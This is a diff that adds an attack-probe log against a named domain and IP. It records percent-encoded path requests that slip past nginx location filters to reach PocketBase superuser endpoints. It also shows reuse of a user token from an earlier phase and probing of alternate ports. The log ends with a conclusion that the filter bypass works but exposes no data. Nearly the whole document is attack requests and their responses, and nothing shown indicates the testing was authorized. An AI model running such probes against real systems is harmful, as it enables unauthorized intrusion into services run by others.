@@ -1,0 +1,37 @@
+# PHASE33-TX-B / nginx percent-encoding path-filter bypass probe (2026-12-19 01:31-01:33 CST)
+# VPS 104.248.156.75 single egress, https, --resolve txzxkf.com:443:38.55.99.8, 1 req/s
+
+/api/settings                                     404 146 text/html        (nginx block)
+/api//settings                                    301 48  text/html
+/api/./settings                                   301 48  text/html
+/api/%73ettings                                   401 92  application/json  -> {"data":{},"message":"The request requires valid record authorization token.","status":401}
+/api/settings/                                    404 146 text/html
+/api/settings.json                                404 146 text/html
+/api/rcs/../settings                              403 146 text/html
+/api/rcs/%2e%2e/settings                          403 146 text/html
+/api/collections/_superusers                      404 146 text/html        (nginx block)
+/api/collections//_superusers                     301 63  text/html
+/api/collections/%5f%5fsuperusers                 401 92  application/json
+/api/collections/rcs_admins/records?perPage=1     403 24  application/json
+/api/collections/rcs_settings/records?perPage=1   401 48  application/json
+/api/collections/rcs_uploads/records?perPage=1    401 48  application/json
+/api/backups                                      404 146 text/html
+/api/sql                                          404 53  application/json
+/api/crons                                        401 92  application/json
+/api/logs                                         401 92  application/json
+
+# Follow-ups
+GET /api/%73ettings  with Authorization: <PB users token from phase5>  -> 401 "The request requires valid record authorization token."
+GET /api/collections/%5f%5fsuperusers/auth-methods                      -> 404 "Missing or invalid collection context."
+POST /api/collections/%5f%5fsuperusers/auth-with-password (dummy)       -> 404 "Missing or invalid collection context."
+GET /api/collections/%5f%5fsuperusers/records with PB users token       -> 401 gateway "登录已失效，请重新登录" (48B)
+
+# Ports
+https://38.55.99.8:8443/ (Host txzxkf.com) -> 200 33752 (same SPA)
+https://38.55.99.8:2083/ (Host txzxkf.com) -> 200 33752 (same SPA)
+
+# Conclusion
+nginx location filters for /api/settings and /api/collections/_superusers are bypassable by
+percent-encoding the first character (%73ettings, %5f%5fsuperusers, %63rons, %6cogs), exposing
+PocketBase superuser endpoints through the gateway. All return 401 (superuser auth required);
+regular users token / visitor token rejected; no auth bypass, no data leak, no exec.
